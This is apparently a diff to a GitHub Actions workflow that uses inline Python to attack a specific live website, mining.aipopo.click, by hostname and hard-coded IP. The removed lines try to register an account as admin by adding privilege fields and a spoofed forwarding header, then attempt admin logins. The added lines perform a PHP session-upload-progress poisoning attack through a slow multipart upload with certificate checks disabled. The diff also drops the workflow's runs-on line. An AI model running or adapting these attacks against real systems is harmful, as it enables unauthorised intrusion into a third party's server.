@@ -3,16 +3,23 @@ on:
   workflow_dispatch:
 jobs:
   quick:
-    runs-on: ubuntu-latest
     steps:
-      - name: mass
+      - name: sesswarn
         run: |
           python3 - <<'PY'
-          import requests,time,random,string
-          A='https://mining.aipopo.click'; em=f'massadmin{int(time.time())}@mailinator.com'; pw='KnownAdmin!2026'
-          d={'email':em,'password':pw,'confirm_password':pw,'invite_code':'ABAKYWFZ','device_id':''.join(random.choices(string.ascii_letters,k=32)),'username':'admin','role':'admin','is_admin':1,'admin':1,'user_type':'admin','level':1}
-          r=requests.post(A+'/api/auth/register',json=d,headers={'X-Forwarded-For':'203.0.113.77'},timeout=15); print('REG',r.status_code,r.text[:500],flush=True)
-          for u in ['admin',em]:
-            rr=requests.post(A+'/admin/login.php',data={'username':u,'password':pw},allow_redirects=False,timeout=15)
-            print('LOGIN',u,rr.status_code,rr.headers.get('location'),'ERR' if '用户名或密码错误' in rr.text else rr.text[:200].replace('\n',' '),flush=True)
+          import requests,http.client,ssl,threading,time,uuid
+          H='mining.aipopo.click'; IP='134.122.128.29'; CTX=ssl._create_unverified_context(); B='https://'+H
+          r=requests.get(B+'/admin/login.php',timeout=10); sid=r.headers['set-cookie'].split('PHPSESSID=')[1].split(';')[0]; print('SID',sid,flush=True)
+          key='x|BAD'
+          def post():
+            c=http.client.HTTPSConnection(IP,443,context=CTX,timeout=20); bd='----'+uuid.uuid4().hex
+            pre=(f'--{bd}\r\nContent-Disposition: form-data; name="PHP_SESSION_UPLOAD_PROGRESS"\r\n\r\n{key}\r\n--{bd}\r\nContent-Disposition: form-data; name="file"; filename="a"\r\n\r\n').encode(); postb=f'\r\n--{bd}--\r\n'.encode(); total=len(pre)+8*1024*1024+len(postb)
+            c.putrequest('POST','/admin/login.php',skip_host=True); c.putheader('Host',H); c.putheader('Cookie','PHPSESSID='+sid); c.putheader('Content-Type','multipart/form-data; boundary='+bd); c.putheader('Content-Length',str(total)); c.endheaders(); c.send(pre)
+            for _ in range(32): c.send(b'Q'*(256*1024)); time.sleep(.2)
+            c.send(postb); rr=c.getresponse(); print('POST',rr.status,rr.getheader('set-cookie'),flush=True); print('POSTBODY',rr.read(500).decode(errors='replace')[:300],flush=True); c.close()
+          t=threading.Thread(target=post,daemon=True); t.start(); time.sleep(1)
+          for i in range(4):
+            rr=requests.get(B+'/admin/login.php',headers={'Cookie':'PHPSESSID='+sid},timeout=10)
+            print('GET',i,rr.status,len(rr.content),'WARN',('Warning' in rr.text or 'Notice' in rr.text or 'session_start' in rr.text),rr.text[-300:].replace('\n',' '),flush=True); time.sleep(.5)
+          t.join(timeout=2)
           PY
